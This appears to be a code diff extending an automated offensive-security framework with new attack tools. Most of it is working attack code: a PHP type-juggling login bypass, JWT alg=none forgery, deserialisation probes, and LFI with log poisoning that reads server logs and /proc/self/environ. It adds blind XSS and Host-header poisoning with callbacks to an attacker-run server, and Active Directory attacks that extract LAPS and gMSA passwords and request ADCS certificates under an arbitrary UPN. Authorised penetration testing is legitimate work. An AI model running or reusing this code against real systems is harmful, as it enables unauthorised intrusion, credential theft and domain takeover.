@@ -87,6 +87,8 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "ssrf_test": ssrf_test,
         "nosqli_test": nosqli_test,
         "xxe_test": xxe_test,
+        "jwt_test": jwt_test,
+        "deserialization_test": deserialization_test,
         "vhost_discovery": vhost_discovery,
         "upload_test": upload_test,
         "mimikatz_dump": mimikatz_dump,
@@ -101,8 +103,12 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "authenticated_scan": authenticated_scan,
         "lateral_exec": lateral_exec,
         "kerberoast": kerberoast,
+        "ad_recon": ad_recon,
         "pass_the_hash": pass_the_hash,
         "dcsync": dcsync,
+        "gmsa_read": gmsa_read,
+        "laps_read": laps_read,
+        "adcs_enrol": adcs_enrol,
         "rce_command": rce_command,
         "post_recon": post_recon,
         "local_privesc_check": local_privesc_check,
@@ -475,6 +481,30 @@ def content_discovery(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         full = url.rstrip("/") + item["path"]
         outcome.assets.append(AssetCandidate("endpoint", full, {
             "url": full, "status": item["status"], "size": item["size"], "source": "content_discovery"}))
+    git = _technique("git_dir_exposure")
+    if git is not None and git.payloads:
+        for path in git.payloads:
+            probe_url = url.rstrip("/") + path
+            body = out / "git-exposure.body"
+            probe = ctx.run(Command(label="content_discovery", tool="curl",
+                                    argv=["-sS", "-k", "--max-time", "15", "-o", str(body),
+                                          "-w", "%{http_code}", probe_url],
+                                    targets=[host],
+                                    timeout=ctx.app.config.offensive.timeouts.get("content_discovery", 600)),
+                            out_dir=out)
+            if probe.status in ("unavailable", "timeout", "cancelled", "scope"):
+                return probe
+            if not probe.succeeded:
+                continue
+            status = _int(ctx.read_text(probe.stdout_path, 4096).strip())
+            if status and 200 <= status < 400:
+                outcome.assets.append(AssetCandidate("endpoint", probe_url, {
+                    "url": probe_url, "status": status, "source": "git_exposure", "git": True}))
+                outcome.assets.append(AssetCandidate("vulnerability", f"git:{probe_url}", {
+                    "type": "git_exposure", "url": probe_url, "status": status,
+                    "severity": "high", "evidence": f"{probe_url} is reachable (HTTP {status})"}))
+                outcome.facts.append(IntentFact("http.git_exposed",
+                                                {"url": probe_url, "status": status}, "content_discovery"))
     outcome.summary = (f"content discovery on {url}: {len(found)} path(s) returned a response"
                        + (f" (wordlist {used})" if used else ""))
     outcome.facts.append(IntentFact("web.paths",
@@ -533,16 +563,57 @@ def vuln_scan(intent: Intent, ctx: ToolContext) -> ToolOutcome:
 def sqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     url = intent.target
     out = ctx.artifact_dir(intent)
+    host = urlparse(url).hostname or url
+    # Type-juggling authentication bypass (PHP loose-comparison magic hashes) against a login form.
+    juggle_confirmed: dict | None = None
+    juggle = _technique("type_juggling_bypass")
+    data = intent.payload.get("data")
+    if juggle is not None and juggle.payloads and data:
+        fields = parse_qsl(data, keep_blank_values=True)
+        username_field = _username_field(fields)
+        password_field = _password_field(fields)
+        if username_field and password_field:
+            for value in juggle.payloads:
+                body = urlencode([(k, value if k == password_field else "admin" if k == username_field else "x")
+                                  for k, _ in fields])
+                headers_file = out / "juggle.headers"
+                body_file = out / "juggle.body"
+                probe = ctx.run(Command(label="sqli_test", tool="curl",
+                                        argv=["-sS", "-k", "--max-time", "20", "-X", "POST", "-d", body,
+                                              "-D", str(headers_file), "-o", str(body_file),
+                                              "-w", "%{http_code}", url],
+                                        targets=[host],
+                                        timeout=ctx.app.config.offensive.timeouts.get("sqli_test", 600)),
+                                out_dir=out)
+                if probe.status in ("unavailable", "timeout", "cancelled", "scope"):
+                    return probe
+                if not probe.succeeded:
+                    continue
+                status = _int(ctx.read_text(probe.stdout_path, 4096).strip())
+                headers = ctx.read_text(headers_file, 256_000)
+                body_text = ctx.read_text(body_file, 512_000)
+                if _auth_bypass(status, _header(headers, "location"), body_text, juggle.error_markers):
+                    juggle_confirmed = {"payload": value}
+                    break
     technique = intent.payload.get("technique") or "B"
     argv = ["-u", url, "--batch", "--smart", "--level=1", "--risk=1", "--threads=1",
             "--timeout=10", "--retries=1", f"--technique={technique}", "--output-dir", str(out / "sqlmap")]
-    if intent.payload.get("data"):
-        argv += ["--data", intent.payload["data"]]
+    if data:
+        argv += ["--data", data]
     cmd = Command(label="sqli_test", tool="sqlmap", argv=argv,
-                  targets=[urlparse(url).hostname or url],
-                  timeout=ctx.app.config.offensive.timeouts.get("sqli_test", 600))
+                  targets=[host], timeout=ctx.app.config.offensive.timeouts.get("sqli_test", 600))
     result = ctx.run(cmd, out_dir=out)
     if not result.succeeded:
+        if juggle_confirmed is not None:
+            result.assets.append(AssetCandidate("vulnerability", f"type_juggling:{url}", {
+                "type": "type_juggling", "url": url, "parameter": "password",
+                "payload": juggle_confirmed["payload"], "severity": "high",
+                "evidence": "a PHP loose-comparison magic hash bypassed authentication"}))
+            result.facts.append(IntentFact("sqli.type_juggling", result.assets[-1].value, "sqli_test"))
+            result.summary = f"type-juggling authentication bypass confirmed on {url}"
+            result.artifacts = {"vulnerable": True, "type": "type_juggling"}
+            result.status = "ok"
+            result.sensitive = True
         return result
     text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
     vulnerable = bool(re.search(r"is vulnerable|parameter .* is injectable|sqlmap identified the following injection point", text, re.I))
@@ -563,7 +634,15 @@ def sqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     else:
         result.summary = f"no SQL injection confirmed on {url}"
         result.limitations.append("a bounded sqlmap run cannot prove absence of injection")
-    result.artifacts = {"vulnerable": vulnerable, "parameter": parameter, "dbms": dbms}
+    if juggle_confirmed is not None:
+        result.assets.append(AssetCandidate("vulnerability", f"type_juggling:{url}", {
+            "type": "type_juggling", "url": url, "parameter": "password",
+            "payload": juggle_confirmed["payload"], "severity": "high",
+            "evidence": "a PHP loose-comparison magic hash bypassed authentication"}))
+        result.facts.append(IntentFact("sqli.type_juggling", result.assets[-1].value, "sqli_test"))
+        result.summary += "; type-juggling authentication bypass confirmed"
+    result.artifacts = {"vulnerable": vulnerable, "parameter": parameter, "dbms": dbms,
+                        "type_juggling": juggle_confirmed is not None}
     return result
 
 
@@ -574,6 +653,17 @@ def xss_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     argv = ["url", url, "--silence", "--no-color", "--format", "json", "-o", str(results)]
     if intent.payload.get("data"):
         argv += ["--data", intent.payload["data"]]
+    blind = _technique("blind_xss_oob")
+    callback = None
+    server = None
+    token = None
+    lhost = ctx.app.config.offensive.lhost
+    if blind is not None and blind.payloads and lhost:
+        server = get_oob_server()
+        port = server.start("0.0.0.0", 0)
+        token = secrets.token_hex(8)
+        callback = f"http://{lhost}:{port}/{token}"
+        argv += ["--blind", callback]
     cmd = Command(label="xss_test", tool="dalfox", argv=argv,
                   targets=[urlparse(url).hostname or url],
                   timeout=ctx.app.config.offensive.timeouts.get("xss_test", 300))
@@ -595,10 +685,20 @@ def xss_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
                  "severity": "medium", "evidence": "dalfox reported reflected XSS"}
         result.assets.append(AssetCandidate("vulnerability", f"xss:{url}:{param or 'xss'}", value))
         result.facts.append(IntentFact("xss.confirmed", value, "xss_test"))
-    result.summary = f"XSS test on {url}: {len(confirmed)} reflection(s)"
-    if not confirmed:
+    blind_hit = server is not None and token is not None and server.hit(token)
+    if blind_hit:
+        value = {"type": "xss", "url": url, "parameter": None, "payload": None,
+                 "severity": "medium", "evidence": "a blind XSS callback was received"}
+        result.assets.append(AssetCandidate("vulnerability", f"xss:{url}:blind", value))
+        result.facts.append(IntentFact("xss.confirmed", value, "xss_test"))
+    total = len(confirmed) + (1 if blind_hit else 0)
+    result.summary = f"XSS test on {url}: {total} reflection(s)"
+    if total == 0:
         result.limitations.append("no reflected XSS found; this does not prove absence of XSS")
-    result.artifacts = {"reflections": len(confirmed), "results": results.name}
+    if callback is not None and not blind_hit:
+        result.limitations.append(f"blind XSS callback registered at {callback}; "
+                                  "a hit requires a victim to trigger the stored payload")
+    result.artifacts = {"reflections": total, "results": results.name, "blind_callback": callback}
     return result
 
 
@@ -643,10 +743,10 @@ def _inject_param(url: str, name: str, value: str) -> str:
 def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     url = intent.target
     out = ctx.artifact_dir(intent)
-    tech = _technique("lfi_file_read")
-    if tech is None or not tech.payloads:
-        return ToolOutcome(status="failed", summary="LFI technique unavailable",
-                           error="lfi_file_read is missing from the technique registry",
+    techniques = get_techniques().for_intent("lfi_test")
+    if not techniques:
+        return ToolOutcome(status="failed", summary="LFI techniques unavailable",
+                           error="no lfi_test techniques are present in the technique registry",
                            limitations=["no LFI test ran"])
     params = parse_qsl(urlparse(url).query, keep_blank_values=True)
     if not params:
@@ -656,26 +756,63 @@ def lfi_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     confirmed: list[dict] = []
     last: ToolOutcome | None = None
     body_text = ""
+    override = intent.payload.get("payload")
+    read_techniques = [t for t in techniques if t.name not in ("log_poisoning_lfi", "mail_poisoning_lfi")]
+    # Direct file-read payloads (traversal, stream wrappers, filter chains).
     for name, _ in params[:5]:
-        for payload in _payloads_with_override(tech.payloads, intent.payload.get("payload")):
-            target = _inject_param(url, name, payload)
-            body = out / f"lfi-{name}.body"
-            last = ctx.run(Command(label="lfi_test", tool="curl",
-                                   argv=["-sS", "-k", "--max-time", "20", "-o", str(body), target],
-                                   targets=[host],
-                                   timeout=ctx.app.config.offensive.timeouts.get("lfi_test", 120)),
-                           out_dir=out)
-            if last.status in ("unavailable", "timeout", "cancelled", "scope"):
-                return last
-            body_text = ctx.read_text(body, 512_000)
-            if last.succeeded and any(m in body_text for m in tech.markers):
-                confirmed.append({"parameter": name, "payload": payload})
-                break
+        for ti, tech in enumerate(read_techniques):
+            payloads = _payloads_with_override(tech.payloads, override if ti == 0 else None)
+            for payload in payloads:
+                target = _inject_param(url, name, payload)
+                body = out / f"lfi-{name}.body"
+                last = ctx.run(Command(label="lfi_test", tool="curl",
+                                       argv=["-sS", "-k", "--max-time", "20", "-o", str(body), target],
+                                       targets=[host],
+                                       timeout=ctx.app.config.offensive.timeouts.get("lfi_test", 120)),
+                               out_dir=out)
+                if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+                    return last
+                body_text = ctx.read_text(body, 512_000)
+                if last.succeeded and any(m in body_text for m in tech.markers):
+                    confirmed.append({"parameter": name, "payload": payload, "technique": tech.name})
+                    break
+    # Log poisoning: inject a benign marker into a logged field, then include a log file.
+    poison = next((t for t in techniques if t.name == "log_poisoning_lfi"), None)
+    if poison is not None and poison.payloads and poison.markers:
+        marker = poison.payloads[0]
+        probe = out / "lfi-poison-probe.body"
+        last = ctx.run(Command(label="lfi_test", tool="curl",
+                               argv=["-sS", "-k", "--max-time", "20", "-o", str(probe),
+                                     "-H", f"User-Agent: {marker}", url],
+                               targets=[host],
+                               timeout=ctx.app.config.offensive.timeouts.get("lfi_test", 120)),
+                       out_dir=out)
+        if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+            return last
+        log_paths = ("/var/log/apache2/access.log", "/var/log/apache2/error.log",
+                     "/var/log/nginx/access.log", "/var/log/nginx/error.log",
+                     "/var/log/httpd/access_log", "/var/log/apache/access.log", "/proc/self/environ")
+        for name, _ in params[:5]:
+            for path in log_paths:
+                target = _inject_param(url, name, path)
+                body = out / "lfi-poison.body"
+                last = ctx.run(Command(label="lfi_test", tool="curl",
+                                       argv=["-sS", "-k", "--max-time", "20", "-o", str(body), target],
+                                       targets=[host],
+                                       timeout=ctx.app.config.offensive.timeouts.get("lfi_test", 120)),
+                               out_dir=out)
+                if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+                    return last
+                body_text = ctx.read_text(body, 512_000)
+                if last.succeeded and any(m in body_text for m in poison.markers):
+                    confirmed.append({"parameter": name, "payload": path, "technique": poison.name})
+                    break
     outcome = last if last is not None else ToolOutcome(status="failed", summary=f"LFI test on {url} produced no response")
     outcome.status = "ok"
     for item in confirmed:
         value = {"type": "lfi", "url": url, "parameter": item["parameter"], "payload": item["payload"],
-                 "severity": "high", "evidence": "local file inclusion confirmed (file contents disclosed)"}
+                 "technique": item["technique"], "severity": "high",
+                 "evidence": "local file inclusion confirmed (file contents disclosed)"}
         outcome.assets.append(AssetCandidate("vulnerability", f"lfi:{url}:{item['parameter']}", value))
         outcome.facts.append(IntentFact("lfi.confirmed", value, "lfi_test"))
     outcome.summary = f"LFI test on {url}: {len(confirmed)} parameter(s) vulnerable"
@@ -720,6 +857,29 @@ def ssrf_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
                     confirmed.append({"parameter": name, "callback": callback})
                     break
                 time.sleep(0.5)
+    # Host-header poisoning: a poisoned Host/forwarded header may be reflected into a link or fetched OOB.
+    poison = _technique("reset_host_poisoning")
+    if poison is not None and poison.payloads:
+        server = get_oob_server()
+        port = server.start("0.0.0.0", 0)
+        token = secrets.token_hex(8)
+        callback = f"http://{lhost}:{port}/{token}"
+        for header_name in ("X-Forwarded-Host", "X-Forwarded-For", "Host"):
+            body = out / "host-poison.body"
+            last = ctx.run(Command(label="ssrf_test", tool="curl",
+                                   argv=["-sS", "-k", "--max-time", "20", "-o", str(body),
+                                         "-H", f"{header_name}: {callback}", url],
+                                   targets=[host],
+                                   timeout=ctx.app.config.offensive.timeouts.get("ssrf_test", 120)),
+                           out_dir=out)
+            if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+                return last
+            if last.succeeded:
+                for _ in range(6):
+                    if server.hit(token):
+                        confirmed.append({"parameter": header_name, "callback": callback})
+                        break
+                    time.sleep(0.5)
     outcome = last if last is not None else ToolOutcome(status="failed", summary=f"SSRF test on {url} produced no response")
     outcome.status = "ok"
     for item in confirmed:
@@ -801,6 +961,115 @@ def xxe_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     if not confirmed:
         outcome.limitations.append("no XXE confirmed with the bounded payload set; this does not prove absence")
     outcome.artifacts = {"vulnerable": len(confirmed), "modes": [c["mode"] for c in confirmed],
+                         "response_excerpt": _excerpt(body_text)}
+    return outcome
+
+
+_PASSWORD_FIELDS = ("password", "pass", "pwd", "passwd", "secret", "user_password", "user_pass")
+def jwt_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    tech = _technique("jwt_none_alg")
+    if tech is None or not tech.payloads:
+        return ToolOutcome(status="failed", summary="JWT technique unavailable",
+                           error="jwt_none_alg is missing from the technique registry",
+                           limitations=["no JWT test ran"])
+    host = urlparse(url).hostname or url
+    cookie_name = intent.payload.get("cookie_name") or "token"
+    payloads = _payloads_with_override(tech.payloads, intent.payload.get("token"))
+    confirmed: dict | None = None
+    result = None
+    body_text = ""
+    for payload in payloads:
+        headers_file = out / "jwt.headers"
+        body_file = out / "jwt.body"
+        argv = ["-sS", "-k", "--max-time", "20", "-D", str(headers_file), "-o", str(body_file),
+                "-w", "%{http_code}", "-H", f"Authorization: Bearer {payload}",
+                "-H", f"Cookie: {cookie_name}={payload}", url]
+        result = ctx.run(Command(label="jwt_test", tool="curl", argv=argv, targets=[host],
+                                 timeout=ctx.app.config.offensive.timeouts.get("jwt_test", 120)),
+                         out_dir=out)
+        if result.status in ("unavailable", "timeout", "cancelled", "scope"):
+            return result
+        if not result.succeeded:
+            continue
+        status = _int(ctx.read_text(result.stdout_path, 4096).strip())
+        headers = ctx.read_text(headers_file, 256_000)
+        body_text = ctx.read_text(body_file, 512_000)
+        if _auth_bypass(status, _header(headers, "location"), body_text, tech.error_markers):
+            confirmed = {"token": payload}
+            break
+    if confirmed is None:
+        outcome = result if result is not None else ToolOutcome(status="ok")
+        outcome.status = "ok"
+        outcome.summary = f"JWT test on {url}: alg=none token not accepted"
+        outcome.limitations.append("no alg=none acceptance observed; this does not prove absence")
+        outcome.artifacts = {"vulnerable": False, "response_excerpt": _excerpt(body_text)}
+        return outcome
+    outcome = result
+    outcome.status = "ok"
+    outcome.sensitive = True
+    value = {"type": "jwt_alg_none", "url": url, "mode": "alg_none", "severity": "high",
+             "evidence": "an alg=none JWT (no signature) was accepted"}
+    outcome.assets.append(AssetCandidate("vulnerability", f"jwt:{url}", value))
+    outcome.facts.append(IntentFact("jwt.alg_none", value, "jwt_test"))
+    outcome.summary = f"JWT alg=none signature bypass accepted on {url}"
+    outcome.artifacts = {"vulnerable": True}
+    return outcome
+
+
+def deserialization_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    techniques = get_techniques().for_intent("deserialization_test")
+    if not techniques:
+        return ToolOutcome(status="failed", summary="deserialisation techniques unavailable",
+                           error="no deserialization_test techniques are present in the technique registry",
+                           limitations=["no deserialisation test ran"])
+    host = urlparse(url).hostname or url
+    content_type = intent.payload.get("content_type", "json")
+    confirmed: list[dict] = []
+    last: ToolOutcome | None = None
+    body_text = ""
+    for tech in techniques:
+        for payload in tech.payloads:
+            body_file = out / "deser.body"
+            headers_file = out / "deser.headers"
+            if tech.name == "prototype_pollution_node" and content_type == "json":
+                argv = ["-sS", "-k", "--max-time", "20", "-D", str(headers_file), "-o", str(body_file),
+                        "-w", "%{http_code}", "-H", "Content-Type: application/json",
+                        "--data-binary", payload, url]
+            else:
+                params = parse_qsl(urlparse(url).query, keep_blank_values=True)
+                if not params:
+                    continue
+                target = _inject_param(url, params[0][0], payload)
+                argv = ["-sS", "-k", "--max-time", "20", "-D", str(headers_file), "-o", str(body_file),
+                        "-w", "%{http_code}", target]
+            last = ctx.run(Command(label="deserialization_test", tool="curl", argv=argv, targets=[host],
+                                   timeout=ctx.app.config.offensive.timeouts.get("deserialization_test", 120)),
+                           out_dir=out)
+            if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+                return last
+            if not last.succeeded:
+                continue
+            status = _int(ctx.read_text(last.stdout_path, 4096).strip())
+            body_text = ctx.read_text(body_file, 512_000)
+            if status and 200 <= status < 300 and tech.markers and any(m in body_text for m in tech.markers):
+                confirmed.append({"technique": tech.name, "payload": payload})
+                break
+    outcome = last if last is not None else ToolOutcome(status="failed", summary=f"deserialisation test on {url} produced no response")
+    outcome.status = "ok"
+    for item in confirmed:
+        value = {"type": "deserialization", "url": url, "mode": item["technique"], "payload": item["payload"],
+                 "severity": "high", "evidence": f"unsafe deserialisation marker observed ({item['technique']})"}
+        outcome.assets.append(AssetCandidate("vulnerability", f"deserialization:{url}:{item['technique']}", value))
+        outcome.facts.append(IntentFact("deserialization.confirmed", value, "deserialization_test"))
+    outcome.summary = f"deserialisation test on {url}: {len(confirmed)} technique(s) confirmed"
+    if not confirmed:
+        outcome.limitations.append("no unsafe deserialisation observed; this does not prove absence "
+                                   "(phar needs a reachable gadget chain and is rarely detected generically)")
+    outcome.artifacts = {"vulnerable": len(confirmed), "techniques": [c["technique"] for c in confirmed],
                          "response_excerpt": _excerpt(body_text)}
     return outcome
 
@@ -911,6 +1180,13 @@ def _username_field(fields: list[tuple[str, str]]) -> str | None:
     return fields[0][0] if fields else None
 
 
+def _password_field(fields: list[tuple[str, str]]) -> str | None:
+    for name, _ in fields:
+        if name.lower() in _PASSWORD_FIELDS:
+            return name
+    return None
+
+
 def _nosql_success(status: int | None, location: str | None, set_cookie: str | None, body: str,
                    error_markers: tuple[str, ...]) -> bool:
     if not set_cookie:
@@ -919,6 +1195,19 @@ def _nosql_success(status: int | None, location: str | None, set_cookie: str | N
         loc = (location or "").lower()
         return "login" not in loc and "signin" not in loc
     return not any(marker in body.lower() for marker in error_markers)
+
+
+def _auth_bypass(status: int | None, location: str | None, body: str, error_markers: tuple[str, ...]) -> bool:
+    """A login attempt bypassed auth: no failure marker, and a success status or a redirect away from login."""
+    lowered = body.lower()
+    if any(marker in lowered for marker in error_markers):
+        return False
+    if status is None:
+        return False
+    if 300 <= status < 400:
+        loc = (location or "").lower()
+        return "login" not in loc and "signin" not in loc
+    return 200 <= status < 300
 
 
 _HASH_RE = re.compile(r"\b[a-fA-F0-9]{32}\b")
@@ -1727,6 +2016,69 @@ def lateral_exec(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     return result
 
 
+def ad_recon(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    """Read-only AD credential-graph enumeration over netexec LDAP (delegation, gMSA).
+
+    This only *reads* directory attributes the authenticated account is already permitted to see;
+    it never modifies the directory and never dumps credentials beyond what the account can read.
+    """
+    host = _bare_host(intent.target)
+    domain = intent.payload.get("domain")
+    username = intent.payload.get("username")
+    password = intent.payload.get("password")
+    out = ctx.artifact_dir(intent)
+    observed: list[dict] = []
+    last: ToolOutcome | None = None
+    queries = (
+        ("unconstrained_delegation", r"TRUSTED_FOR_DELEGATION|Unconstrained|trusted for delegation",
+         ["--trusted-for-delegation"]),
+        ("gmsa_account", r"gMSA|Group Managed Service", ["--gmsa"]),
+    )
+    for label, marker, flags in queries:
+        argv = ["ldap", host, "-u", username, "-p", password]
+        if domain:
+            argv += ["-d", domain]
+        argv += flags
+        last = ctx.run(Command(label="ad_recon", tool="netexec", argv=argv, targets=[host],
+                               redact=[password],
+                               timeout=ctx.app.config.offensive.timeouts.get("ad_recon", 180)),
+                       out_dir=out)
+        if last.status in ("unavailable", "timeout", "cancelled", "scope"):
+            return last
+        if not last.succeeded:
+            continue
+        text = ctx.read_text(last.stdout_path, 2_000_000) + "\n" + ctx.read_text(last.stderr_path, 500_000)
+        if re.search(marker, text, re.I):
+            accounts = _ad_accounts(text)
+            observed.append({"type": label, "accounts": accounts, "evidence": _clip(text, 4000)})
+    outcome = last if last is not None else ToolOutcome(status="ok")
+    outcome.status = "ok"
+    outcome.sensitive = bool(observed)
+    for item in observed:
+        value = {"type": item["type"], "host": host, "domain": domain,
+                 "account": (item["accounts"][0] if item["accounts"] else ""),
+                 "detail": ", ".join(item["accounts"][:5]), "evidence": item["evidence"]}
+        outcome.assets.append(AssetCandidate("ad_observation", f"ad:{host}:{item['type']}", value, sensitive=True))
+        outcome.facts.append(IntentFact(f"ad.{item['type']}", value, "ad_recon"))
+    outcome.summary = f"AD credential-graph recon on {host}: {len(observed)} observation(s)"
+    outcome.artifacts = {"observations": len(observed), "types": [o["type"] for o in observed]}
+    if not observed:
+        outcome.limitations.append("no delegation/gMSA posture observed; this does not prove absence")
+    return outcome
+
+
+def _ad_accounts(text: str) -> list[str]:
+    found = []
+    for line in text.splitlines():
+        parts = line.strip().split()
+        if not parts:
+            continue
+        token = parts[0].rstrip(":")
+        if re.fullmatch(r"[A-Za-z0-9._@\\$-]{1,64}", token):
+            found.append(token)
+    return list(dict.fromkeys(found))[:100]
+
+
 def kerberoast(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     domain = intent.payload.get("domain")
     username = intent.payload.get("username")
@@ -1821,6 +2173,138 @@ def dcsync(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     result.artifacts = {"accounts": len(hashes), "dump": dump.name}
     if not hashes:
         result.limitations.append("no hashes returned (the account may lack DCSync rights)")
+    return result
+
+
+def _ad_secret_pairs(text: str) -> list[tuple[str, str]]:
+    """Defensive ``account:secret`` / ``account secret`` extractor for LDAP secret dumps.
+
+    netexec's ``--laps``/``--gmsa`` output is a table whose last two columns are the account and the
+    secret; this is best-effort against that shape and plain ``name:secret`` lines.
+    """
+    pairs: list[tuple[str, str]] = []
+    for line in text.splitlines():
+        line = line.strip()
+        if not line:
+            continue
+        if ":" in line:
+            left, _, right = line.partition(":")
+        else:
+            parts = line.split()
+            if len(parts) < 2:
+                continue
+            left, right = parts[-2], parts[-1]
+        left, right = left.strip(), right.strip()
+        if not re.fullmatch(r"[A-Za-z0-9._@\\$-]{1,128}", left):
+            continue
+        if not right or not re.fullmatch(r"[A-Za-z0-9._/+=-]{1,512}", right):
+            continue
+        if right.startswith(("[", "*", "<")):
+            continue
+        pairs.append((left, right))
+    return pairs
+
+
+def gmsa_read(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_laps_gmsa_read:
+        return ToolOutcome(status="failed", summary="gMSA password read is disabled by configuration",
+                           error="offensive.allow_laps_gmsa_read is false", limitations=["no gMSA password read"])
+    domain = intent.payload.get("domain")
+    username = intent.payload.get("username")
+    password = intent.payload.get("password")
+    account = intent.payload.get("account")
+    host = _bare_host(intent.target)
+    out = ctx.artifact_dir(intent)
+    argv = ["ldap", host, "-u", username, "-p", password, "--gmsa"]
+    if domain:
+        argv += ["-d", domain]
+    cmd = Command(label="gmsa_read", tool="netexec", argv=argv, targets=[host], redact=[password],
+                  timeout=ctx.app.config.offensive.timeouts.get("gmsa_read", 180))
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    secrets = [(a, s) for a, s in _ad_secret_pairs(text) if not account or a == account]
+    for a, s in secrets:
+        result.assets.append(AssetCandidate("hash", f"hash:gmsa:{a}@{domain}",
+                                            {"hash": s, "kind": "gmsa", "username": a, "domain": domain,
+                                             "host": host}, sensitive=True))
+    result.facts.append(IntentFact("gmsa.password_read", {"count": len(secrets), "domain": domain}, "gmsa_read"))
+    result.summary = f"gMSA password read on {host}: {len(secrets)} account(s)"
+    result.sensitive = bool(secrets)
+    result.artifacts = {"accounts": len(secrets)}
+    if not secrets:
+        result.limitations.append("no gMSA passwords returned (the account may lack read rights)")
+    return result
+
+
+def laps_read(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_laps_gmsa_read:
+        return ToolOutcome(status="failed", summary="LAPS password read is disabled by configuration",
+                           error="offensive.allow_laps_gmsa_read is false", limitations=["no LAPS password read"])
+    domain = intent.payload.get("domain")
+    username = intent.payload.get("username")
+    password = intent.payload.get("password")
+    account = intent.payload.get("account")
+    host = _bare_host(intent.target)
+    out = ctx.artifact_dir(intent)
+    argv = ["ldap", host, "-u", username, "-p", password, "--laps"]
+    if domain:
+        argv += ["-d", domain]
+    cmd = Command(label="laps_read", tool="netexec", argv=argv, targets=[host], redact=[password],
+                  timeout=ctx.app.config.offensive.timeouts.get("laps_read", 180))
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    secrets = [(a, s) for a, s in _ad_secret_pairs(text) if not account or a == account]
+    for a, s in secrets:
+        result.assets.append(AssetCandidate("hash", f"hash:laps:{a}@{domain}",
+                                            {"hash": s, "kind": "laps", "username": a, "domain": domain,
+                                             "host": host}, sensitive=True))
+    result.facts.append(IntentFact("laps.password_read", {"count": len(secrets), "domain": domain}, "laps_read"))
+    result.summary = f"LAPS password read on {host}: {len(secrets)} computer(s)"
+    result.sensitive = bool(secrets)
+    result.artifacts = {"computers": len(secrets)}
+    if not secrets:
+        result.limitations.append("no LAPS passwords returned (the account may lack read rights)")
+    return result
+
+
+def adcs_enrol(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_adcs_enrolment:
+        return ToolOutcome(status="failed", summary="ADCS enrolment is disabled by configuration",
+                           error="offensive.allow_adcs_enrolment is false", limitations=["no certificate requested"])
+    domain = intent.payload.get("domain")
+    username = intent.payload.get("username")
+    password = intent.payload.get("password")
+    ca = intent.payload.get("ca")
+    template = intent.payload.get("template")
+    upn = intent.payload.get("upn")
+    host = _bare_host(intent.target)
+    out = ctx.artifact_dir(intent)
+    argv = ["req", "-username", f"{username}@{domain}", "-password", password, "-ca", ca,
+            "-template", template, "-upn", upn, "-dc-ip", host]
+    cmd = Command(label="adcs_enrol", tool="certipy", argv=argv, targets=[host], redact=[password],
+                  timeout=ctx.app.config.offensive.timeouts.get("adcs_enrol", 300))
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    pfx = None
+    m = re.search(r"Saved certificate(?: and private key)?(?: to)?\s+(\S+\.pfx)", text)
+    if m:
+        pfx = m.group(1)
+    obtained = bool(re.search(r"Saved certificate|Saved TGT|Got certificate", text, re.I))
+    if obtained:
+        result.assets.append(AssetCandidate("hash", f"hash:adcs:{upn}@{domain}",
+                                            {"hash": pfx or "certificate", "kind": "adcs", "username": upn,
+                                             "domain": domain, "host": host, "template": template,
+                                             "ca": ca}, sensitive=True))
+    result.facts.append(IntentFact("adcs.certificate", {"obtained": obtained, "template": template}, "adcs_enrol"))
+    result.summary = f"ADCS enrolment on {host}: certificate {'obtained' if obtained else 'not obtained'} (template {template})"
+    result.sensitive = obtained
+    result.artifacts = {"obtained": obtained, "template": template, "ca": ca}
     return result
 
 
